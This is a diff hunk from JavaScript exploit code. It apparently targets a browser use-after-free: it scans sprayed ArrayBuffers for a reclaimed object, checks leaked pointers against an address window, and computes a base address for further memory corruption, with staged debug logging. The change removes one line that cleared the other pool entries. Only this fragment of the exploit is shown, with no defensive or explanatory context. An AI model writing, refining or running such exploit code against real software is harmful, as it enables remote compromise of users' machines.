@@ -110,7 +110,6 @@ function run(){
     for(var n=0;n<pool.length&&!hit;n++){ var v=new DataView(pool[n]); for(var i=0;i<8;i++){ var R=88+104*i; if(R+32<=896&&v.getBigUint64(R+8,true)===0x0000000100000001n){ var self=v.getBigUint64(R,true); var acc=v.getBigUint64(R+24,true); if(self<0x200000000n||self>0x210000000n||acc<0x200000000n||acc>0x210000000n) continue; hit={ab:pool[n],base:self-BigInt(R+16),acc:acc,n:n}; break; } } }
     _hk("[5] UAF scan done hit="+(!!hit)+" pool="+pool.length);
     if(!hit){ plog("X1408S-S1","MISS fired="+fired); return; }
-    for(var pi=0;pi<pool.length;pi++){ if(pool[pi]!==hit.ab) pool[pi]=null; } pool=[];
     var B=hit.base; var Bbig=B; var stale=hit.ab; var u8=new Uint8Array(stale); var dv=new DataView(stale);
     plog("X1408S-S1","B=0x"+B.toString(16)+" acc=0x"+hit.acc.toString(16));
     var ctx1=ctx, fam1=fam;
